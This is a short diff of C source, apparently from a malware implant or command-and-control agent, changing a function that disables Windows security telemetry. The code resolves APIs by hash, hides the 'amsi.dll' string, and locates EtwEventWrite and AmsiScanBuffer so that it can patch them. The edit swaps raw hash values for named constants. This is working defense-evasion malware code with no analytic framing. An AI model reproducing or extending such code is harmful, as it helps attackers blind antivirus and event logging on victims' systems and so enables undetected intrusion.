@@ -41,7 +41,7 @@ static void PatchEtwAmsi()
 
 	HMODULE hNtdll = GetModuleAddress(HASH_LIB_NTDLL);
 	if (hNtdll) {
-		PVOID pEtwEventWrite = GetSymbolAddress(hNtdll, 0x65b4a1c9);
+		PVOID pEtwEventWrite = GetSymbolAddress(hNtdll, HASH_FUNC_ETWEVENTWRITE);
 		if (pEtwEventWrite) {
 			PVOID pBase = pEtwEventWrite;
 			SIZE_T sz = 1;
@@ -62,7 +62,7 @@ static void PatchEtwAmsi()
 	CHAR amsi_c[9] = { 'a', 'm', 's', 'i', '.', 'd', 'l', 'l', 0 };
 	HMODULE hAmsi = ApiWin->LoadLibraryA(amsi_c);
 	if (hAmsi) {
-		PVOID pAmsiScanBuffer = GetSymbolAddress(hAmsi, 0x6aede52b);
+		PVOID pAmsiScanBuffer = GetSymbolAddress(hAmsi, HASH_FUNC_AMSISCANBUFFER);
 		if (pAmsiScanBuffer) {
 			PVOID pBase = pAmsiScanBuffer;
 			SIZE_T sz = 8;
